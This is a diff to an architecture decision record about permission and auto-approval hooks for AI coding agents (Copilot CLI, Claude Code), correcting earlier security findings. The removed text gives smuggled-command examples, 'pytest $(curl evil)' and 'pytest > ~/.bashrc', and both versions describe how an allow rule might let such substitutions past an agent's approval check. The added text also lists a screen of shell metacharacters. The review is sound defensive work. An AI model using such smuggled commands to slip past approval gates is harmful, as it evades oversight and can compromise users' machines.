@@ -5,24 +5,31 @@ is not the clean swap #3217 assumed. Status: accepted. D-A is internal-only and
 PR #3293 implemented Retirement. D-B was initially keep-as-hook, then explicitly
 superseded by deletion after a deeper security review.
 
-## Three verified findings (2026-07-20)
+## Three verified findings (2026-07-20; 1 and 2 corrected 2026-12-30)
 
-1. **Copilot has no repo-committed permission surface; `skill_first_guard`
-   self-neutered before retirement.** Copilot CLI 1.0.72 ships no permission
-   file a repo can commit. The retired `invoke_skill_first_guard.py` returned 0
+1. **Copilot has no committed command-rule surface; `skill_first_guard`
+   self-neutered before retirement.** Copilot CLI now reads a committed
+   `.github/copilot/settings.json`, but it holds no command or tool rules. On
+   2026-12-30, 1.0.130-18 refused `permissions.allow` and `permissions.deny`
+   there; it accepts blocks for URLs, MCP servers, and skills. Upstream request:
+   `github/copilot-cli#5297`. The retired `invoke_skill_first_guard.py` returned 0
    when
    `skip_if_consumer_repo("skill-first-guard")` is true (git origin != ai-agents),
    so it enforces ONLY in this repo and ships dead to every consumer. A permission
    rule has no target on Copilot. Fix if kept: remove self-neuter + use `_plugin_root`
    (module lines 32-44) for script discovery instead of `project_path/.claude/...`.
 
-2. **Migrating `test_auto_approval` to Claude `permissions.allow` widens an
-   auto-approve path (risk 7/10).** The hook screens 9 metacharacters
-   (`;|&<>$` backtick `\n\r`) BEFORE pattern matching. Claude v2.1.x
-   `permissions.allow` splits on separators (`&& || ; |` newlines) but NOT command
-   substitution `$(...)`/backticks or redirects `<>`. So `Bash(pytest *)` would
-   auto-approve `pytest $(curl evil)` and `pytest > ~/.bashrc`. A deny companion
-   cannot cleanly close it (global scope, undocumented `$` glob escaping).
+2. **Claude `permissions.allow` has no documented equivalent of the
+   `test_auto_approval` screen.** The hook rejected 9 metacharacters
+   (`;|&<>$` backtick `\n\r`) before pattern matching. The 2026-07-20 text said
+   `Bash(pytest *)` would auto-approve `pytest $(curl evil)` and
+   `pytest > ~/.bashrc` (risk 7/10). That was wrong for the current version: on
+   2026-12-30, Claude Code 2.1.358 (headless, `default` mode, trusted committed
+   rule) auto-approved 0 of 10 runs across `$(touch sub-ran)`, the same command
+   in backticks, and `>` redirects, and ran the plain command 4 of 4. The
+   permissions page covers redirect targets. It does not say how an allow rule
+   treats substitution, so a probe result is not a contract. Evidence:
+   `.project-toolkit/critique/ADR-085-amendment-2026-12-30-claims-ledger.md`.
 
 3. **A runner name is not a safety boundary.** Exact `pytest`, Pester, and
    package-test commands still execute repository-controlled fixtures, imports,
